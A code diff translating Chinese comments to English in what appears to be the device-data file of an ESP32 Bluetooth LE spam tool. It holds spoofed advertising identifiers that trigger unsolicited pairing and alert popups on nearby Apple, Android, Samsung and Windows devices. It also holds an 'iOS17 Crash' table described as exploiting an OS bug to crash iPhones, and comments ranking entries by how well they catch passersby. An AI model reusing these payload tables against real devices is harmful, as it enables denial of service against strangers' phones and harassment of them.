@@ -1,29 +1,29 @@
 // ============================================================================
-// BLE广播数据包生成器（全协议支持版）
+// BLE Advertising Packet Generator (Full Protocol Support)
 // ============================================================================
 #include <Arduino.h>
 #include <esp_system.h>
 #include "devices.hpp"
 
-// ==================== 协议常量定义 ====================
-// BLE 广播包中的厂商 ID（Company ID）和服务 UUID
-const uint8_t APPLE_MANU_ID_LOW  = 0x4C;       // 苹果厂商 ID 低字节（小端序）
-const uint8_t APPLE_MANU_ID_HIGH = 0x00;       // 苹果厂商 ID 高字节（完整: 0x004C）
-const uint8_t FP_SERVICE_UUID_1  = 0x2C;       // Google Fast Pair 服务 UUID 低字节
-const uint8_t FP_SERVICE_UUID_2  = 0xFE;       // Google Fast Pair 服务 UUID 高字节（完整: 0xFE2C）
-const uint8_t SAMSUNG_MANU_ID_LOW = 0x75;      // 三星厂商 ID 低字节
-const uint8_t SAMSUNG_MANU_ID_HIGH = 0x00;     // 三星厂商 ID 高字节（完整: 0x0075）
-const uint8_t MICROSOFT_MANU_ID_LOW = 0x06;    // 微软厂商 ID 低字节
-const uint8_t MICROSOFT_MANU_ID_HIGH = 0x00;   // 微软厂商 ID 高字节（完整: 0x0006）
-const uint8_t LOVESPOUSE_MANU_ID_LOW = 0x6D;   // Lovespouse 厂商 ID 低字节（完整: 0x006D）
-const uint8_t LOVESPOUSE_MANU_ID_HIGH = 0x00;  // Lovespouse 厂商 ID 高字节
+// ==================== Protocol Constants ====================
+// Company IDs and Service UUIDs in BLE advertising packets
+const uint8_t APPLE_MANU_ID_LOW  = 0x4C;       // Apple Company ID low byte (little-endian)
+const uint8_t APPLE_MANU_ID_HIGH = 0x00;       // Apple Company ID high byte (full: 0x004C)
+const uint8_t FP_SERVICE_UUID_1  = 0x2C;       // Google Fast Pair Service UUID low byte
+const uint8_t FP_SERVICE_UUID_2  = 0xFE;       // Google Fast Pair Service UUID high byte (full: 0xFE2C)
+const uint8_t SAMSUNG_MANU_ID_LOW = 0x75;      // Samsung Company ID low byte
+const uint8_t SAMSUNG_MANU_ID_HIGH = 0x00;     // Samsung Company ID high byte (full: 0x0075)
+const uint8_t MICROSOFT_MANU_ID_LOW = 0x06;    // Microsoft Company ID low byte
+const uint8_t MICROSOFT_MANU_ID_HIGH = 0x00;   // Microsoft Company ID high byte (full: 0x0006)
+const uint8_t LOVESPOUSE_MANU_ID_LOW = 0x6D;   // Lovespouse Company ID low byte (full: 0x006D)
+const uint8_t LOVESPOUSE_MANU_ID_HIGH = 0x00;  // Lovespouse Company ID high byte
 
 
-// ==================== 苹果设备列表（Audio/Setup） ====================
-// 包含苹果音频设备（AirPods系列、Beats系列）和设置设备（AppleTV、HomePod、iPhone等）
-// 结构: {设备名称, modelId, 包类型, bodySeed}
+// ==================== Apple Device List (Audio/Setup) ====================
+// Includes Apple audio devices (AirPods, Beats series) and setup devices (AppleTV, HomePod, iPhone, etc.)
+// Format: {device name, modelId, packet type, bodySeed}
 const AppleDevice ALL_DEVICES[] = {
-  // ========== 苹果音频设备（APPLE_AUDIO 类型） ==========
+  // ========== Apple Audio Devices (APPLE_AUDIO) ==========
   {"AirPods",                   0x02, APPLE_AUDIO, 0x01},
   {"PowerBeats",                0x03, APPLE_AUDIO, 0x02},
   {"Beats X",                   0x05, APPLE_AUDIO, 0x03},
@@ -46,38 +46,38 @@ const AppleDevice ALL_DEVICES[] = {
   {"Beats Solo Buds",           0x26, APPLE_AUDIO, 0x14},
   {"PowerBeats Fit",            0x2f, APPLE_AUDIO, 0x15},
   
-  // ========== 苹果设置设备（APPLE_SETUP 类型） ==========
+  // ========== Apple Setup Devices (APPLE_SETUP) ==========
   {"AppleTV Setup",             0x01, APPLE_SETUP, 0x20},
-  {"迁移号码",                  0x02, APPLE_SETUP, 0x21},
-  {"AppleTV 配对",              0x06, APPLE_SETUP, 0x22},
-  {"设置新iPhone",              0x09, APPLE_SETUP, 0x23},
+  {"Transfer Phone Number",     0x02, APPLE_SETUP, 0x21},
+  {"AppleTV Pair",              0x06, APPLE_SETUP, 0x22},
+  {"Setup New iPhone",          0x09, APPLE_SETUP, 0x23},
   {"HomePod Setup",             0x0b, APPLE_SETUP, 0x24},
-  {"AppleTV HomeKit 设置",      0x0d, APPLE_SETUP, 0x25},
-  {"AppleTV 键盘设置",          0x13, APPLE_SETUP, 0x26},
-  {"电视色彩平衡",              0x1e, APPLE_SETUP, 0x27},
-  {"AppleTV 新用户",            0x20, APPLE_SETUP, 0x28},
+  {"AppleTV HomeKit Setup",     0x0d, APPLE_SETUP, 0x25},
+  {"AppleTV Keyboard Setup",    0x13, APPLE_SETUP, 0x26},
+  {"TV Color Balance",          0x1e, APPLE_SETUP, 0x27},
+  {"AppleTV New User",          0x20, APPLE_SETUP, 0x28},
   {"Vision Pro",                0x24, APPLE_SETUP, 0x29},
-  {"AppleTV 连接网络",          0x27, APPLE_SETUP, 0x2A},
-  {"AppleTV AppleID 设置",      0x2b, APPLE_SETUP, 0x2B},
-  {"AppleTV 无线音频同步",      0xc0, APPLE_SETUP, 0x2C},
-  {"盗版水果耳机",              0x0E, APPLE_AUDIO, 0x50},
-  {"至尊版本华为耳机",           0x0F, APPLE_AUDIO, 0x51},
-  {"遥遥领先耳机",              0x14, APPLE_AUDIO, 0x52},
-  {"V50吃炸鸡",                 0x01, APPLE_SETUP, 0x53},
-  {"北佬-捞佬",                 0x0B, APPLE_SETUP, 0x54},
+  {"AppleTV Connect to Network",0x27, APPLE_SETUP, 0x2A},
+  {"AppleTV AppleID Setup",     0x2b, APPLE_SETUP, 0x2B},
+  {"AppleTV Wireless Audio Sync",0xc0, APPLE_SETUP, 0x2C},
+  {"Bootleg Apple Earbuds",     0x0E, APPLE_AUDIO, 0x50},
+  {"Supreme Huawei Earbuds",    0x0F, APPLE_AUDIO, 0x51},
+  {"Far Ahead Earbuds",         0x14, APPLE_AUDIO, 0x52},
+  {"V50 Fried Chicken",         0x01, APPLE_SETUP, 0x53},
+  {"Northerner-Southerner",     0x0B, APPLE_SETUP, 0x54},
 };
 const int NUM_APPLE_DEVICES = sizeof(ALL_DEVICES) / sizeof(ALL_DEVICES[0]);
 
-// ==================== Google Fast Pair 设备列表 ====================
-// 共 467 个设备，包含各大品牌的真无线耳机、音箱、手机等
-//现在删减到150个设备
-// 数据来源于 Google Fast Pair 官方设备数据库
+// ==================== Google Fast Pair Device List ====================
+// 467 devices originally, including TWS earbuds, speakers, phones from major brands
+// Currently trimmed to 150 devices
+// Data sourced from the official Google Fast Pair device database
 const FastPairDevice FAST_PAIR_DEVICES[] = {
   // adidas
   {"adidas RPT-02 SOL", {0xDA, 0xE0, 0x96}},
   {"adidas Z.N.E. 01", {0xA8, 0x3C, 0x10}},
 
-  // AIAIAI / AKG / 铁三角
+  // AIAIAI / AKG / Audio-Technica
   {"AIAIAI TMA-2 (H60)", {0x00, 0x20, 0x00}},
   {"AKG N9 Hybrid", {0x9B, 0x73, 0x39}},
   {"ATH-CK1TW", {0x02, 0xD8, 0x15}},
@@ -100,7 +100,7 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   // Beats
   {"Beats Studio Buds", {0x03, 0x8F, 0x16}},
 
-  // boAt 印度热门耳机
+  // boAt (popular in India)
   {"boAt Airdopes 621", {0x00, 0xA1, 0x68}},
   {"boAt Airdopes 441", {0x1F, 0x58, 0x65}},
   {"boAt Airdopes 452", {0x64, 0x16, 0x30}},
@@ -117,14 +117,14 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   {"Cleer FLOW II", {0x8A, 0x3D, 0x00}},
   {"Cleer HALO", {0xD7, 0xE3, 0xEB}},
 
-  // 漫步者 EDIFIER
+  // EDIFIER
   {"EDIFIER NeoBuds Pro 2", {0x9C, 0xE3, 0xC7}},
   {"EDIFIER W320TN", {0x99, 0x43, 0x74}},
 
   // Fitbit
   {"Fitbit Charge 4", {0x5C, 0xEE, 0x3C}},
 
-  // Google Pixel 系列
+  // Google Pixel series
   {"Google Pixel Buds", {0x00, 0x00, 0x06}},
   {"Google Pixel buds 2", {0x06, 0x00, 0x00}},
   {"Pixel Buds A-Series", {0x8B, 0x66, 0xAB}},
@@ -142,7 +142,7 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   // Jaybird
   {"Jaybird Vista 2", {0xC8, 0x77, 0x7E}},
 
-  // JBL 海量主流型号
+  // JBL mainstream models
   {"JBL LIVE PRO+ TWS", {0xF5, 0x24, 0x94}},
   {"JBL CLUB ONE", {0xA8, 0x00, 0x1A}},
   {"JBL ENDURANCE PEAK 3", {0xD9, 0x33, 0xA7}},
@@ -173,7 +173,7 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   // JLab
   {"JLab Epic Air ANC", {0x9C, 0xF0, 0x8F}},
 
-  // LG TONE 颈挂/TWS
+  // LG TONE neckband / TWS
   {"LG HBS-1010", {0xF0, 0x03, 0x04}},
   {"LG HBS-1120", {0xF0, 0x03, 0x07}},
   {"LG HBS-835S", {0x00, 0x03, 0xF0}},
@@ -184,7 +184,7 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   // Libratone
   {"Libratone Q Adapt On-Ear", {0x00, 0x30, 0x00}},
 
-  // Sony 全线热门耳机音箱
+  // Sony popular headphones & speakers
   {"LinkBuds", {0x91, 0x7E, 0x46}},
   {"LinkBuds S", {0x1F, 0x18, 0x1A}},
   {"Sony WF-1000X", {0x00, 0xC9, 0x5C}},
@@ -219,7 +219,7 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   {"Razer Hammerhead TWS", {0x0E, 0x30, 0xC3}},
   {"Razer Hammerhead TWS X", {0x72, 0xEF, 0x8D}},
 
-  // 国产主流 Fast Pair
+  // Mainstream Chinese brands Fast Pair
   {"Xiaomi Buds 4 Pro", {0xDE, 0xEA, 0x86}},
   {"Xiaomi Redmi Buds 4 Active", {0xD9, 0x06, 0x17}},
   {"Xiaomi Redmi Buds 4 Lite", {0xC8, 0xC6, 0x41}},
@@ -229,79 +229,79 @@ const FastPairDevice FAST_PAIR_DEVICES[] = {
   {"OPPO Enco Air3 Pro", {0x06, 0xC1, 0x97}},
   {"OnePlus Buds Z", {0xE0, 0x76, 0x34}},
 
-  // ===== 新增 Fast Pair 设备（2025-2026 有效型号） =====
+  // ===== Newly Added Fast Pair Devices (2025-2026 valid models) =====
 
-// ----- Sony 新品 -----
-{"Sony WH-1000XM6", {0xD4, 0x46, 0xA8}},          // 索尼旗舰头戴新品[reference:4]
-{"Sony WF-C710N", {0x1F, 0xBB, 0x51}},            // 索尼新款降噪豆[reference:5]
-{"Sony WF-1000XM6", {0x8A, 0x8F, 0x24}},          // 索尼旗舰降噪豆新品
+// ----- Sony New Releases -----
+{"Sony WH-1000XM6", {0xD4, 0x46, 0xA8}},          // Sony flagship over-ear[reference:4]
+{"Sony WF-C710N", {0x1F, 0xBB, 0x51}},            // Sony new ANC earbuds[reference:5]
+{"Sony WF-1000XM6", {0x8A, 0x8F, 0x24}},          // Sony new flagship ANC earbuds
 
-// ----- Beats 全系列（Android 生态友好）-----
-{"Beats Solo Buds", {0x26, 0x20, 0x00}},          // Beats 新款[reference:6]
-{"Beats Studio Buds+", {0x16, 0x20, 0x00}},       // Beats 升级款[reference:7]
-{"Beats Solo 4", {0x25, 0x20, 0x00}},             // Beats Solo 第四代[reference:8]
-{"Beats Studio Pro", {0x17, 0x20, 0x00}},         // Beats 旗舰款[reference:9]
+// ----- Beats Full Lineup (Android ecosystem friendly) -----
+{"Beats Solo Buds", {0x26, 0x20, 0x00}},          // Beats new release[reference:6]
+{"Beats Studio Buds+", {0x16, 0x20, 0x00}},       // Beats upgraded model[reference:7]
+{"Beats Solo 4", {0x25, 0x20, 0x00}},             // Beats Solo 4th gen[reference:8]
+{"Beats Studio Pro", {0x17, 0x20, 0x00}},         // Beats flagship model[reference:9]
 
-// ----- JBL 新品 -----
-{"JBL Tune Beam 2", {0x76, 0x98, 0xBA}},          // JBL Tune 系列新款
-{"JBL Tune Buds 2", {0x0F, 0x23, 0x2B}},          // JBL Buds 升级款
-{"JBL Live Pro 3", {0x6C, 0x4D, 0xE6}},           // JBL Live 系列新款
-{"JBL Endurance Peak 4", {0xD9, 0x33, 0xA8}},     // JBL 运动系列
+// ----- JBL New Releases -----
+{"JBL Tune Beam 2", {0x76, 0x98, 0xBA}},          // JBL Tune series new model
+{"JBL Tune Buds 2", {0x0F, 0x23, 0x2B}},          // JBL Buds upgraded model
+{"JBL Live Pro 3", {0x6C, 0x4D, 0xE6}},           // JBL Live series new model
+{"JBL Endurance Peak 4", {0xD9, 0x33, 0xA8}},     // JBL sports series
 
 // ----- soundcore (Anker) -----
-{"soundcore Liberty 4", {0x65, 0x87, 0xA9}},      // Anker 旗舰款[reference:10]
-{"soundcore Sport X20", {0xCB, 0x52, 0x9E}},      // Anker 运动款
-{"soundcore AeroFit", {0xDE, 0xDD, 0x70}},        // Anker 开放式耳机
+{"soundcore Liberty 4", {0x65, 0x87, 0xA9}},      // Anker flagship[reference:10]
+{"soundcore Sport X20", {0xCB, 0x52, 0x9E}},      // Anker sports model
+{"soundcore AeroFit", {0xDE, 0xDD, 0x70}},        // Anker open-ear headphones
 
 // ----- Jabra -----
-{"Jabra Elite 8 Active", {0xDA, 0x45, 0x78}},     // Jabra 运动旗舰[reference:11]
-{"Jabra Elite 10 Gen 2", {0xDA, 0xD3, 0xA7}},     // Jabra 旗舰升级款
-{"Jabra Evolve2 85", {0xC7, 0x9B, 0x92}},         // Jabra 商务旗舰
+{"Jabra Elite 8 Active", {0xDA, 0x45, 0x78}},     // Jabra sports flagship[reference:11]
+{"Jabra Elite 10 Gen 2", {0xDA, 0xD3, 0xA7}},     // Jabra flagship upgrade
+{"Jabra Evolve2 85", {0xC7, 0x9B, 0x92}},         // Jabra business flagship
 
 // ----- Google / Pixel -----
-{"Pixel Buds Pro 2", {0x43, 0x65, 0x87}},         // Google Pixel Buds 新款
-{"Pixel Tablet", {0x9A, 0xDB, 0x12}},             // Google Pixel 平板
+{"Pixel Buds Pro 2", {0x43, 0x65, 0x87}},         // Google Pixel Buds new release
+{"Pixel Tablet", {0x9A, 0xDB, 0x12}},             // Google Pixel Tablet
 
-// ----- 铁三角 (Audio-Technica) -----
-{"ATH-S220BT", {0xD7, 0x10, 0x30}},               // 铁三角新款[reference:12]
-{"ATH-TWX9", {0xCA, 0x70, 0x31}},                 // 铁三角旗舰降噪豆
+// ----- Audio-Technica -----
+{"ATH-S220BT", {0xD7, 0x10, 0x30}},               // Audio-Technica new model[reference:12]
+{"ATH-TWX9", {0xCA, 0x70, 0x31}},                 // Audio-Technica flagship ANC earbuds
 
-// ----- 其他品牌 -----
-{"Nothing Ear (3)", {0xDE, 0xE8, 0xC1}},          // Nothing 新款
-{"Nothing Ear Stick 2", {0xDE, 0xE8, 0xC2}},      // Nothing 半入耳新款
-{"Marshall Motif II ANC", {0xD8, 0x05, 0x8D}},    // Marshall 降噪款[reference:13]
-{"Marshall Major V", {0x05, 0x0F, 0x0D}},         // Marshall 头戴新款
-{"Oladance OWS Pro", {0x8E, 0x46, 0x67}},         // Oladance 开放式旗舰
-{"Shure AONIC 50 Gen 2", {0x00, 0x5B, 0xC4}},     // Shure 旗舰头戴
-{"Nokia Clarity Earbuds 2", {0x8B, 0xB0, 0xA1}},  // Nokia 新款
-{"B&O Beoplay EX", {0xD6, 0xE8, 0x71}},           // B&O 旗舰真无线
-{"Bose QuietComfort Ultra", {0x5B, 0xAC, 0xD7}},  // Bose 新款（已存在可替换）
+// ----- Other Brands -----
+{"Nothing Ear (3)", {0xDE, 0xE8, 0xC1}},          // Nothing new release
+{"Nothing Ear Stick 2", {0xDE, 0xE8, 0xC2}},      // Nothing half-in-ear new release
+{"Marshall Motif II ANC", {0xD8, 0x05, 0x8D}},    // Marshall ANC model[reference:13]
+{"Marshall Major V", {0x05, 0x0F, 0x0D}},         // Marshall over-ear new release
+{"Oladance OWS Pro", {0x8E, 0x46, 0x67}},         // Oladance open-ear flagship
+{"Shure AONIC 50 Gen 2", {0x00, 0x5B, 0xC4}},     // Shure flagship over-ear
+{"Nokia Clarity Earbuds 2", {0x8B, 0xB0, 0xA1}},  // Nokia new release
+{"B&O Beoplay EX", {0xD6, 0xE8, 0x71}},           // B&O flagship TWS
+{"Bose QuietComfort Ultra", {0x5B, 0xAC, 0xD7}},  // Bose new model (replaceable if duplicate)
 
-// ----- 国产主流品牌 -----
-{"Xiaomi Buds 5", {0xDE, 0xEA, 0x87}},            // 小米 Buds 新款
-{"Xiaomi Redmi Buds 5", {0xC8, 0xC6, 0x42}},      // 红米 Buds 新款
-{"realme Buds Air 6", {0x32, 0x54, 0x76}},        // realme 新款
-{"OPPO Enco Free 4", {0x06, 0xC1, 0x98}},         // OPPO 新款
-{"OnePlus Buds 3", {0xE0, 0x76, 0x35}},           // OnePlus 新款
-{"Honor Choice Earbuds X", {0x61, 0x29, 0x08}},   // 荣耀耳机新款
+// ----- Mainstream Chinese Brands -----
+{"Xiaomi Buds 5", {0xDE, 0xEA, 0x87}},            // Xiaomi Buds new release
+{"Xiaomi Redmi Buds 5", {0xC8, 0xC6, 0x42}},      // Redmi Buds new release
+{"realme Buds Air 6", {0x32, 0x54, 0x76}},        // realme new release
+{"OPPO Enco Free 4", {0x06, 0xC1, 0x98}},         // OPPO new release
+{"OnePlus Buds 3", {0xE0, 0x76, 0x35}},           // OnePlus new release
+{"Honor Choice Earbuds X", {0x61, 0x29, 0x08}},   // Honor new earbuds
 };
 const int NUM_FASTPAIR_DEVICES = sizeof(FAST_PAIR_DEVICES) / sizeof(FAST_PAIR_DEVICES[0]);
 
-// ==================== 用户自定义广播设备（已迁移到 ALL_DEVICES） ====================
+// ==================== Custom Broadcast Devices (Migrated to ALL_DEVICES) ====================
 /*
 const CustomDevice CUSTOM_DEVICES[] = {
-  {"盗版水果耳机",        0x0E, APPLE_AUDIO, 0x50},
-  {"至尊版本华为耳机",    0x0F, APPLE_AUDIO, 0x51},
-  {"遥遥领先耳机",        0x14, APPLE_AUDIO, 0x52},
-  {"V50吃炸鸡",           0x01, APPLE_SETUP, 0x53},
-  {"北佬-捞佬",           0x0B, APPLE_SETUP, 0x54},
+  {"Bootleg Apple Earbuds", 0x0E, APPLE_AUDIO, 0x50},
+  {"Supreme Huawei Earbuds",0x0F, APPLE_AUDIO, 0x51},
+  {"Far Ahead Earbuds",     0x14, APPLE_AUDIO, 0x52},
+  {"V50 Fried Chicken",     0x01, APPLE_SETUP, 0x53},
+  {"Northerner-Southerner", 0x0B, APPLE_SETUP, 0x54},
 };
 const int NUM_CUSTOM_DEVICES = sizeof(CUSTOM_DEVICES) / sizeof(CUSTOM_DEVICES[0]);
 */
 
-// ==================== Apple Continuity Action Modal 设备列表 ====================
-// Action Modal 是苹果的动作弹窗协议，模拟NFC扫描效果，触发系统级弹窗
-// 结构: {设备名称, actionId[2]} - actionId 决定弹窗内容和行为
+// ==================== Apple Continuity Action Modal Device List ====================
+// Action Modal is Apple's action popup protocol, simulating an NFC scan to trigger system popups
+// Format: {device name, actionId[2]} - actionId determines popup content and behavior
 const AppleActionModalDevice APPLE_ACTION_MODAL_DEVICES[] = {
   {"AppleTV AutoFill",           {0x13, 0x00}},
   {"Software Update",            {0x21, 0x00}},
@@ -323,9 +323,9 @@ const AppleActionModalDevice APPLE_ACTION_MODAL_DEVICES[] = {
 };
 const int NUM_APPLE_ACTION_MODAL_DEVICES = sizeof(APPLE_ACTION_MODAL_DEVICES) / sizeof(APPLE_ACTION_MODAL_DEVICES[0]);
 
-// ==================== Apple Continuity iOS17 Crash 设备列表 ====================
-// iOS17 Crash 协议利用苹果系统漏洞，发送特定格式的广播包可导致 iOS 设备崩溃
-// 结构: {设备名称, actionId[2]} - 与 Action Modal 相同的 actionId，包格式不同
+// ==================== Apple Continuity iOS17 Crash Device List ====================
+// The iOS17 Crash protocol exploits an Apple OS bug where malformed packets can crash iOS devices
+// Format: {device name, actionId[2]} - same actionId values as Action Modal, different packet format
 const AppleIos17CrashDevice APPLE_IOS17_CRASH_DEVICES[] = {
   {"AppleTV AutoFill",           {0x13, 0x00}},
   {"AppleTV Connecting",         {0x27, 0x00}},
@@ -346,19 +346,19 @@ const AppleIos17CrashDevice APPLE_IOS17_CRASH_DEVICES[] = {
 };
 const int NUM_APPLE_IOS17_CRASH_DEVICES = sizeof(APPLE_IOS17_CRASH_DEVICES) / sizeof(APPLE_IOS17_CRASH_DEVICES[0]);
 
-// ==================== Apple Airtag 设备列表 ====================
-// Airtag 是苹果的物品追踪器，广播特定格式的包会触发 iPhone 的"查找"弹窗
-// 结构: {设备名称, modelId[4]} - modelId 区分普通 Airtag 和 Hermes 等联名款
+// ==================== Apple Airtag Device List ====================
+// Airtag is Apple's item tracker; broadcasting specific packets triggers the iPhone "Find My" popup
+// Format: {device name, modelId[4]} - modelId distinguishes standard Airtag from Hermes/co-branded editions
 const AppleAirtagDevice APPLE_AIRTAG_DEVICES[] = {
   {"Airtag",                     {0x00, 0x55, 0x00, 0x00}},
   {"Hermes Airtag",              {0x00, 0x30, 0x00, 0x00}},
 };
 const int NUM_APPLE_AIRTAG_DEVICES = sizeof(APPLE_AIRTAG_DEVICES) / sizeof(APPLE_AIRTAG_DEVICES[0]);
 
-// ==================== Apple Not Your Device 设备列表 ====================
-// "非你的设备"弹窗协议，当 iPhone 检测到不属于用户的 AirPods/Beats 时触发
-// 包含大量颜色变体（如 AirPods Max 的红色、蓝色等），共约 100 个设备
-// 结构: {设备名称, modelId[4]} - modelId 包含型号和颜色信息
+// ==================== Apple Not Your Device List ====================
+// "Not Your Device" popup protocol, triggered when an iPhone detects AirPods/Beats not belonging to the user
+// Includes many color variants (e.g., red/blue AirPods Max), ~100 devices total
+// Format: {device name, modelId[4]} - modelId contains model and color info
 const AppleNotYourDevice APPLE_NOT_YOUR_DEVICE_DEVICES[] = {
   {"AirPods Pro", {0x0E, 0x20, 0x00, 0x00}},
   {"AirPods Max", {0x0A, 0x20, 0x00, 0x00}},
@@ -463,9 +463,9 @@ const AppleNotYourDevice APPLE_NOT_YOUR_DEVICE_DEVICES[] = {
 };
 const int NUM_APPLE_NOT_YOUR_DEVICE_DEVICES = sizeof(APPLE_NOT_YOUR_DEVICE_DEVICES) / sizeof(APPLE_NOT_YOUR_DEVICE_DEVICES[0]);
 
-// ==================== Samsung Easy Setup Buds 设备列表 ====================
-// 三星耳机 Easy Setup 协议，触发三星手机的快速配对弹窗
-// 结构: {设备名称, modelId[3]} - modelId 包含耳机型号和颜色信息
+// ==================== Samsung Easy Setup Buds Device List ====================
+// Samsung Earbuds Easy Setup protocol, triggers quick pairing popup on Samsung phones
+// Format: {device name, modelId[3]} - modelId contains earbud model and color info
 const SamsungBudsDevice SAMSUNG_BUDS_DEVICES[] = {
   {"Fallback Buds",              {0xEE, 0x7A, 0x0C}},
   {"Fallback Dots",              {0x9D, 0x17, 0x00}},
@@ -490,9 +490,9 @@ const SamsungBudsDevice SAMSUNG_BUDS_DEVICES[] = {
 };
 const int NUM_SAMSUNG_BUDS_DEVICES = sizeof(SAMSUNG_BUDS_DEVICES) / sizeof(SAMSUNG_BUDS_DEVICES[0]);
 
-// ==================== Samsung Easy Setup Watch 设备列表 ====================
-// 三星手表 Easy Setup 协议，触发三星手机的手表配对弹窗
-// 结构: {设备名称, modelId[2]} - modelId 区分不同型号和尺寸的手表
+// ==================== Samsung Easy Setup Watch Device List ====================
+// Samsung Watch Easy Setup protocol, triggers watch pairing popup on Samsung phones
+// Format: {device name, modelId[2]} - modelId distinguishes watch models and sizes
 const SamsungWatchDevice SAMSUNG_WATCH_DEVICES[] = {
   {"Fallback Watch",             {0x1A, 0x00}},
   {"Green Watch6 Classic 43m",   {0x20, 0x00}},
@@ -523,8 +523,8 @@ const SamsungWatchDevice SAMSUNG_WATCH_DEVICES[] = {
 };
 const int NUM_SAMSUNG_WATCH_DEVICES = sizeof(SAMSUNG_WATCH_DEVICES) / sizeof(SAMSUNG_WATCH_DEVICES[0]);
 
-// ==================== Fast Pair Debug 设备列表 ====================
-// Fast Pair 调试模式设备，用于开发者调试和测试，包含各类测试用设备
+// ==================== Fast Pair Debug Device List ====================
+// Fast Pair debug mode devices for developer debugging and testing, including various test devices
 const FastPairDevice FAST_PAIR_DEBUG_DEVICES[] = {
   {"Flipper Zero",               {0xD9, 0x9C, 0xA1}},
   {"Free Robux",                 {0x77, 0xFF, 0x67}},
@@ -544,8 +544,8 @@ const FastPairDevice FAST_PAIR_DEBUG_DEVICES[] = {
 };
 const int NUM_FAST_PAIR_DEBUG_DEVICES = sizeof(FAST_PAIR_DEBUG_DEVICES) / sizeof(FAST_PAIR_DEBUG_DEVICES[0]);
 
-// ==================== Fast Pair Non Production 设备列表 ====================
-// Fast Pair 非生产环境设备，包含 Android Auto、测试设备等
+// ==================== Fast Pair Non Production Device List ====================
+// Fast Pair non-production devices, including Android Auto, test devices, etc.
 const FastPairDevice FAST_PAIR_NON_PRODUCTION_DEVICES[] = {
   {"Android Auto",               {0x00, 0x00, 0x07}},
   {"Android Auto 2",             {0x07, 0x00, 0x00}},
@@ -579,8 +579,8 @@ const FastPairDevice FAST_PAIR_NON_PRODUCTION_DEVICES[] = {
 };
 const int NUM_FAST_PAIR_NON_PRODUCTION_DEVICES = sizeof(FAST_PAIR_NON_PRODUCTION_DEVICES) / sizeof(FAST_PAIR_NON_PRODUCTION_DEVICES[0]);
 
-// ==================== Fast Pair Phone Setup 设备列表 ====================
-// Fast Pair 手机设置设备，用于手机间的数据传输和快速设置（如 Google Gphones Transfer）
+// ==================== Fast Pair Phone Setup Device List ====================
+// Fast Pair phone setup devices for phone-to-phone data transfer and quick setup (e.g., Google Gphones Transfer)
 const FastPairDevice FAST_PAIR_PHONE_SETUP_DEVICES[] = {
   {"Google Gphones Transfer",    {0x00, 0x00, 0x0C}},
   {"Galaxy S23 Ultra",           {0x05, 0x77, 0xB1}},
@@ -588,9 +588,9 @@ const FastPairDevice FAST_PAIR_PHONE_SETUP_DEVICES[] = {
 };
 const int NUM_FAST_PAIR_PHONE_SETUP_DEVICES = sizeof(FAST_PAIR_PHONE_SETUP_DEVICES) / sizeof(FAST_PAIR_PHONE_SETUP_DEVICES[0]);
 
-// ==================== Lovespouse Play 设备列表 ====================
-// Lovespouse 是一种蓝牙音箱控制协议，Play 指令用于触发音箱播放指定内容
-// 结构: {设备名称, commandId[6]} - commandId 决定播放内容
+// ==================== Lovespouse Play Device List ====================
+// Lovespouse is a Bluetooth speaker control protocol; Play commands trigger playback of specific content
+// Format: {device name, commandId[6]} - commandId determines playback content
 const LovespouseDevice LOVESPOUSE_PLAY_DEVICES[] = {
   {"Classic 1",                  {0xE4, 0x9C, 0x6C, 0x00, 0x00, 0x00}},
   {"Classic 2",                  {0xE7, 0x07, 0x5E, 0x00, 0x00, 0x00}},
@@ -622,8 +622,8 @@ const LovespouseDevice LOVESPOUSE_PLAY_DEVICES[] = {
 };
 const int NUM_LOVESPOUSE_PLAY_DEVICES = sizeof(LOVESPOUSE_PLAY_DEVICES) / sizeof(LOVESPOUSE_PLAY_DEVICES[0]);
 
-// ==================== Lovespouse Stop 设备列表 ====================
-// Lovespouse Stop 指令用于停止音箱当前播放的内容
+// ==================== Lovespouse Stop Device List ====================
+// Lovespouse Stop commands are used to stop current speaker playback
 const LovespouseDevice LOVESPOUSE_STOP_DEVICES[] = {
   {"Classic Stop",               {0xE5, 0x15, 0x7D, 0x00, 0x00, 0x00}},
   {"Independent 1 Stop",         {0xD5, 0x96, 0x4C, 0x00, 0x00, 0x00}},
@@ -631,67 +631,67 @@ const LovespouseDevice LOVESPOUSE_STOP_DEVICES[] = {
 };
 const int NUM_LOVESPOUSE_STOP_DEVICES = sizeof(LOVESPOUSE_STOP_DEVICES) / sizeof(LOVESPOUSE_STOP_DEVICES[0]);
 
-// ==================== Microsoft Swift Pair 设备列表 ====================
-// Microsoft Swift Pair 协议，用于 Windows 设备的快速配对
+// ==================== Microsoft Swift Pair Device List ====================
+// Microsoft Swift Pair protocol for Windows quick pairing
 const SwiftPairDevice SWIFT_PAIR_DEVICES[] = {
    // =====================================================
-  //  第一梯队：微软生态亲儿子（触发率最高，推荐置顶）
+  //  Tier 1: Microsoft Ecosystem (Highest trigger rate, recommended at top)
   // =====================================================
-  {"Surface Headset"},          // 微软官方耳机，弹窗自然
-  {"Surface Earbuds"},          // 微软真无线耳机
-  {"Xbox Headset"},             // 游戏玩家常用
-  {"Xbox Wireless"},            // Xbox 无线适配器
+  {"Surface Headset"},          // Official Microsoft headset, natural popup
+  {"Surface Earbuds"},          // Microsoft TWS earbuds
+  {"Xbox Headset"},             // Popular among gamers
+  {"Xbox Wireless"},            // Xbox wireless adapter
   
   // =====================================================
-  //  第二梯队：顶级音频设备（路人识别率高）
+  //  Tier 2: Flagship Audio Devices (High recognition)
   // =====================================================
-  {"Sony WH-1000XM5"},          // 索尼旗舰降噪
-  {"Sony WF-1000XM5"},          // 索尼旗舰降噪豆
-  {"Bose QC Ultra"},            // 博士新旗舰
-  {"Bose QuietComfort 45"},     // 博士经典款（注意字数 19，恰好）
-  {"JBL Tune 770NC"},           // 主打款，识别度高
-  {"Sennheiser HD 450BT"},      // 森海塞尔口碑款（19字符）
-  {"Audio-Technica ATH"},       // 铁三角经典系列
+  {"Sony WH-1000XM5"},          // Sony flagship ANC over-ear
+  {"Sony WF-1000XM5"},          // Sony flagship ANC earbuds
+  {"Bose QC Ultra"},            // Bose new flagship
+  {"Bose QuietComfort 45"},     // Bose classic (19 chars, exact fit)
+  {"JBL Tune 770NC"},           // Popular model, high recognition
+  {"Sennheiser HD 450BT"},      // Well-regarded Sennheiser model (19 chars)
